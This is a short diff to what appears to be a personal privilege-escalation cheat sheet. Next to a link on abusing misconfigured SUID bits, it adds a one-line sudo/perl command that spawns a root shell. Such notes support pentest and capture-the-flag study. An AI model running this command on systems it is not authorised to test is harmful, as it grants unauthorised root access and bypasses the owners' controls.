@@ -22,4 +22,6 @@ Or
 ## Vim basic
 * https://null-byte.wonderhowto.com/how-to/use-misconfigured-suid-bit-escalate-privileges-get-root-0173929/
 
+## Run shell from Perl
+* `sudo /usr/bin/perl -e 'exec "/bin/sh";'`
 
